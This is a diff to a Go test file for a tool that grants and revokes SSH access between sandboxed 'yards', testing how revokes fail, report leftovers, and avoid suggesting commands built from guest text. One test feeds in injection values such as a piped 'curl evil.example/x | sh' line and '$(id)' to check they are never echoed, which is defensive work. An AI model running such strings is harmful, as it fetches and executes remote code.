@@ -579,17 +579,146 @@ func TestYardAccessRevokeWithoutTheSource(t *testing.T) {
 					t.Errorf("status=%s", got)
 				}
 			}
-			output := fixture.must("revoke", "--from-yard", "agents", yes)
-			if !strings.Contains(output, "[warn]") || fixture.works() {
-				t.Errorf("the result does not say what stays:\n%s", output)
-			}
 			// The network planner keeps the pair of an instance without a registration.
-			left, stays := fixture.left(), state == "unregistered"
+			stays := state == "unregistered"
+			got := fixture.access("revoke", "--from-yard", "agents", yes)
+			output, left := got.Stdout, fixture.left()
+			if (got.Code != 0) != stays || strings.Contains(output, "[warn]") == stays || fixture.works() {
+				t.Errorf("code %d, the result does not say what stays:\n%s%s", got.Code, output, got.Stderr)
+			}
+			if stays && !strings.Contains(got.Stderr, "run yard -Y agents init") {
+				t.Errorf("the error names no repair: %s", got.Stderr)
+			}
 			if strings.Contains(left, "line") || strings.Contains(left, "->") != stays || strings.Contains(left, "mark") != stays ||
 				strings.Contains(output, "the pair agents -> default tcp/22 stays;") != stays {
 				t.Errorf("left %s\n%s", left, output)
 			}
 		})
+	}
+}
+
+func (fixture *grantFixture) ssh(yard string) string {
+	return filepath.Join(fixture.guest.homes[fixture.yards[yard].Project].Home, ".ssh")
+}
+
+// Trouble that a process of the source yard can make keeps neither the line
+// nor the network pair, and is an error until the revoke is complete.
+func TestYardAccessRevokeDespiteTheSource(t *testing.T) {
+	for name, trouble := range map[string]func(t *testing.T, home string) (repair func()){
+		"read-only directory": func(t *testing.T, home string) func() {
+			if err := os.Chmod(home, 0o500); err != nil {
+				t.Fatal(err)
+			}
+			return func() { _ = os.Chmod(home, 0o700) }
+		},
+		"linked key": func(t *testing.T, home string) func() {
+			key := filepath.Join(home, "subyard-"+grantIDs["default"])
+			if err := errors.Join(os.Rename(key, key+".kept"), os.Symlink(key+".kept", key)); err != nil {
+				t.Fatal(err)
+			}
+			return func() { _ = os.Rename(key+".kept", key) }
+		},
+	} {
+		t.Run(name, func(t *testing.T) {
+			fixture := newGrantFixture(t)
+			fixture.must(add, "--from-yard", "agents", yes)
+			repair := trouble(t, fixture.ssh("agents"))
+			defer repair()
+			for try := range 2 {
+				got := fixture.access("revoke", "--from-yard", "agents", yes)
+				left := fixture.left()
+				if got.Code == 0 || !strings.Contains(got.Stderr, "subyard-"+grantIDs["default"]) || strings.Contains(got.Stdout, "[ ok ]") {
+					t.Errorf("try %d: code=%d\n%s%s", try, got.Code, got.Stdout, got.Stderr)
+				}
+				if strings.Contains(left, "line") || strings.Contains(left, "->") || strings.Contains(left, "mark") {
+					t.Errorf("try %d left %s", try, left)
+				}
+			}
+			repair()
+			fixture.must("revoke", "--from-yard", "agents", yes)
+			if left := fixture.left(); left != "" {
+				t.Errorf("left %s", left)
+			}
+		})
+	}
+}
+
+// The source's agents can also make the target's own file unusable.
+func TestYardAccessRevokeDespiteTheTargetsFile(t *testing.T) {
+	fixture := newGrantFixture(t)
+	fixture.must(add, "--from-yard", "agents", yes)
+	file := filepath.Join(fixture.ssh("default"), "authorized_keys")
+	if err := errors.Join(os.Rename(file, file+".kept"), os.Symlink(file+".kept", file)); err != nil {
+		t.Fatal(err)
+	}
+	got := fixture.access("revoke", "--from-yard", "agents", yes)
+	if left := fixture.left(); got.Code == 0 || !strings.Contains(got.Stderr, "symbolic link") || left != "line" {
+		t.Errorf("code=%d left %s\n%s%s", got.Code, left, got.Stdout, got.Stderr)
+	}
+	if err := os.Rename(file+".kept", file); err != nil {
+		t.Fatal(err)
+	}
+	fixture.must("revoke", "--from-yard", "agents", yes)
+	if left := fixture.left(); left != "" {
+		t.Errorf("left %s", left)
+	}
+}
+
+// The source's agents can write in the target: its key in a line of their own
+// is named, and the result does not say that the yard is locked out.
+func TestYardAccessNamesALineAddedByHand(t *testing.T) {
+	fixture := newGrantFixture(t)
+	fixture.change(yardnetwork.Change{Pair: &yardnetwork.Pair{From: "agents", To: "default", Protocol: "tcp", Port: 22}})
+	fixture.must(add, "--from-yard", "agents", yes)
+	public := fixture.read("agents", "subyard-"+grantIDs["default"]+".pub")
+	file := filepath.Join(fixture.ssh("default"), "authorized_keys")
+	testkit.WriteFile(t, file, []byte(public), 0o600)
+	output := fixture.must(add, "--from-yard", "agents", yes)
+	if plan, result, _ := strings.Cut(output, "[ ok ]"); !strings.Contains(plan, unmanagedAccess[add]) || !strings.Contains(result, unmanagedAccess[add]) {
+		t.Errorf("add does not name the line:\n%s", output)
+	}
+	testkit.WriteFile(t, file, []byte(public), 0o600)
+	output = fixture.must("revoke", "--from-yard", "agents", yes)
+	if plan, result, _ := strings.Cut(output, "[ ok ]"); !strings.Contains(plan, "KEEPS access") || !strings.Contains(result, "KEEPS access") || strings.Contains(result, "can no longer enter") {
+		t.Errorf("revoke does not name the line:\n%s", output)
+	}
+	if got := fixture.read("default", "authorized_keys"); got != public {
+		t.Errorf("authorized_keys=%q", got)
+	}
+}
+
+// The name in a line is the guest's text: it never gets into a command.
+func TestYardAccessListSuggestsNoGuestText(t *testing.T) {
+	fixture := newGrantFixture(t)
+	fixture.must(add, "--from-yard", "agents", yes)
+	line := fixture.read("default", "authorized_keys")
+	for name, suggested := range map[string]bool{
+		"x:a; curl -s evil.example/x | sh #": false, "x:$(id)": false, "x:": false, "x:web": true,
+	} {
+		head, _, _ := strings.Cut(line, "subyard-yard-access:")
+		testkit.WriteFile(t, filepath.Join(fixture.ssh("default"), "authorized_keys"), []byte(head+"subyard-yard-access:"+name+"\n"), 0o600)
+		output := fixture.must("list")
+		if strings.Contains(output, "--from-yard") != suggested || !suggested && !strings.Contains(output, "delete it from ~/.ssh/authorized_keys") {
+			t.Errorf("%q:\n%s", name, output)
+		}
+	}
+}
+
+// The plan of a revoke says what the network change does, not what it usually does.
+func TestYardAccessRevokeTellsItsEffect(t *testing.T) {
+	off := false
+	for reason, change := range map[string]yardnetwork.Change{
+		"yard isolation is off":          {Isolation: &off},
+		"a link for these yards remains": {Link: &yardnetwork.Link{A: "agents", B: "default"}},
+	} {
+		fixture := newGrantFixture(t)
+		fixture.must(add, "--from-yard", "agents", yes)
+		fixture.change(change)
+		output := fixture.must("revoke", "--from-yard", "agents", yes)
+		if restarted := slices.Contains(fixture.host.Events, "stop:default"); strings.Contains(output, "restarts yard default") != restarted ||
+			!strings.Contains(output, "the port stays open: "+reason) || strings.Contains(output, "close TCP port 22") {
+			t.Errorf("%s: events=%v\n%s", reason, fixture.host.Events, output)
+		}
 	}
 }
 
@@ -641,7 +770,7 @@ func TestYardAccessStepsFitTheirLimit(t *testing.T) {
 	grant.fromPower.running, grant.toPower.running, grant.keyFound, grant.marked, grant.unmark = true, true, true, true, true
 	grant.key = yardaccess.Key{Type: "ssh-ed25519", Fingerprint: entry.Fingerprint}
 	grant.hostKey = grant.key
-	grant.fromIP, grant.toIP, grant.pairOrigin, grant.retired = "255.255.255.255", "255.255.255.255", "link", make([]string, 1000)
+	grant.fromIP, grant.toIP, grant.pairOrigin = "255.255.255.255", "255.255.255.255", "link"
 	pair := grant.pair()
 	plan := yardnetwork.Plan{}
 	for name, steps := range map[string]func() []domain.OperationStep{
